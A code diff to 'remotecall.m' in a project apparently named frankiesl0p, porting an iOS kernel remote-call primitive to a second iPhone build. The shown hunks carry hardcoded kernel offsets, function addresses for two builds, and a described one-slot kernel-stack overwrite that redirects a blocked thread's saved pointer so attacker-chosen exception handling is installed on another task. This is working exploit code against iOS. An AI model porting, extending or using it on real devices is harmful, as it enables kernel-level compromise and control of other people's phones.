@@ -2,7 +2,8 @@
 //  remotecall.m
 //  frankiesl0p
 //
-//  RemoteCall for iPhone12,8 / iOS 27.2.1 (24B156).
+//  RemoteCall for iPhone12,8 / iOS 27.2.1 (24B156) and
+//  iPhone12,1 / iOS 27.2 (24B119).
 //
 //  Step 1 (this file, self-test): validate the Mach exception path used to
 //  capture a remote function's return value.  A thread is created in our own
@@ -570,7 +571,7 @@ int frankiesl0p_rc_statetest(void)
 }
 
 // ---------------------------------------------------------------------------
-// RemoteCall core for iOS 27.2.1 (24B156, A13)
+// RemoteCall core for A13 (24B156 / 24B119)
 //
 // Mechanism (same as darksword's TaskRop, offsets re-measured for 27):
 //  1. A suspended syscall thread is pointed at thread_set_exception_ports()
@@ -591,7 +592,7 @@ int frankiesl0p_rc_statetest(void)
 //     fault.  Finally the original state restores the thread.
 // ---------------------------------------------------------------------------
 
-// Live-verified offsets (24B156, A13).
+// A13 offsets, identical in the exact 24B156 and 24B119 kernels.
 #define RC_TASK_THREADS         0x50    // task.threads queue head (next at +0x50)
 #define RC_TASK_ITK_SPACE       0x310
 #define RC_TASK_EXC_GUARD       0x5ec   // task_exc_guard (32-bit)
@@ -942,23 +943,24 @@ static uint64_t rc_stack_saved_state(uint64_t thread)
     return unp;
 }
 
-// thread_set_exception_ports_internal (0xfffffff00a16525c, 24B156) fetches
-// tro = get_thread_ro(thread) before the inlined lck_mtx_lock and keeps it
-// in x27 across the blocking slow-path call at 0xa165388; the post-lock
-// code loads [x27,#0x30] (tro_exc_actions).  struct arm_kernel_saved_state
-// stores x19..x28 at offsets 0x00..0x48, so the blocked thread's tro local
-// is exactly the qword at kstackptr+0x40.  Overwrite that one slot: the
-// wake-up restores x27 from it and the syscall installs our action on the
-// target's thread_ro.  One 8-byte store; no kernel-stack read is performed
-// (bulk-reading a stack page wedges the transport).
-// thread_set_exception_ports_internal calls lck_mtx_lock at 0xa165388 and
-// continues at 0xa16538c.  lck_mtx_lock (0xa16d09c) saves the incoming x27
-// (the tro pointer) at [sp+0x18] (stp x28,x27,[sp,#0x10]) and then reuses
-// x27 as scratch, so the
-// register slot in the context-saved state carries the callee's value, not
-// tro.  The frame is found by its saved return address; with
-// fp = sp+0x60 the spill sits at fp-0x48.
-#define RC_LR_AFTER_MTX_LOCK 0xfffffff00a16538cULL
+// On 24B156 thread_set_exception_ports_internal is at 0xfffffff00a16525c and
+// calls lck_mtx_lock at 0xa165388, continuing at 0xa16538c.  On 24B119 the
+// same code is at 0xfffffff00a1f925c, calls lck_mtx_lock at 0xa1f9388, and
+// continues at 0xa1f938c.  rc_compat_init selects the exact build's
+// continuation.  The function fetches tro = get_thread_ro(thread) before the
+// inlined lck_mtx_lock and keeps it in x27 across the blocking slow-path
+// call; the post-lock code loads [x27,#0x30] (tro_exc_actions).  struct
+// arm_kernel_saved_state stores x19..x28 at offsets 0x00..0x48, so the
+// blocked thread's tro local is exactly the qword at kstackptr+0x40.
+// Overwrite that one slot: the wake-up restores x27 from it and the syscall
+// installs our action on the target's thread_ro.  One 8-byte store; no
+// kernel-stack read is performed (bulk-reading a stack page wedges the
+// transport).
+// lck_mtx_lock (0xa16d09c on 24B156, 0xa20109c on 24B119) saves the incoming
+// x27 (the tro pointer) at [sp+0x18] (stp x28,x27,[sp,#0x10]) and then reuses
+// x27 as scratch, so the register slot in the context-saved state carries the
+// callee's value, not tro.  The frame is found by its saved return address;
+// with fp = sp+0x60 the spill sits at fp-0x48.
 #define RC_MTX_X27_SPILL_FROM_FP (-0x48)
 
 static uint64_t rc_find_spilled_tro(uint64_t kstack)
@@ -966,7 +968,7 @@ static uint64_t rc_find_spilled_tro(uint64_t kstack)
     uint64_t fp = rc64_safe(kstack + 0x50);
     uint64_t sp = rc64_safe(kstack + 0x60);
     uint64_t slide = gSystemInfo.kernelConstant.slide;
-    uint64_t wantLr = RC_LR_AFTER_MTX_LOCK + slide;
+    uint64_t wantLr = gRCLrAfterMtxLockStatic + slide;
     NSLog(@"[rc] install: saved fp=%#llx sp=%#llx slide=%#llx wantLr=%#llx",
           fp, sp, slide, wantLr);
     for (int i = 0; i < 20; i++) {
